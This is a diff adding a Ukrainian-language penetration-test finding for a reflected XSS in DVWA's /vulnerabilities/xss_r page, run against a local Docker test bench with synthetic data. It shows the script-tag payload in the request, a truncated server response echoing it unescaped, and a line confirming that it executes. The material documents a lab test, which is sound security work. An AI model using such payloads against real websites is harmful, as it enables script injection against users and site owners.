@@ -1,0 +1,17 @@
+# В4. Відображений XSS (CWE-79, OWASP A03:2021) — /vulnerabilities/xss_r
+# Ціль: http://127.0.0.1:8080 (стенд Docker Compose, сервіс dvwa, Apache/www-data). Дані синтетичні.
+
+=== ЗАПИТ ===
+GET /vulnerabilities/xss_r/?name=<script>document.body.insertAdjacentHTML('afterbegin','<h1 id=xsspoc>XSS4 FIRED</h1>')</script>
+
+=== ВІДПОВІДЬ СЕРВЕРА (код 200), фрагмент ===
+ocument.body.insertAdjacentHTML('afterbegin','<h1 id=xsspoc>XSS4 FIRED</h1>')</script></pre>
+	</div>
+
+	<h2>More Information</h2>
+	<ul>
+		<li><a href="https://owasp.org/www-community/attacks/xss/" target="_blank">https://owasp.org/www-community/attacks/xss/</a></li>
+		<li><a href="https://owasp.org/www-communi
+
+=== ОЗНАКА ЕКСПЛУАТАЦІЇ ===
+Навантаження повернулося в HTML без екранування (знайдено дослівно: True) і виконується в браузері, додаючи банер 'XSS4 FIRED'.
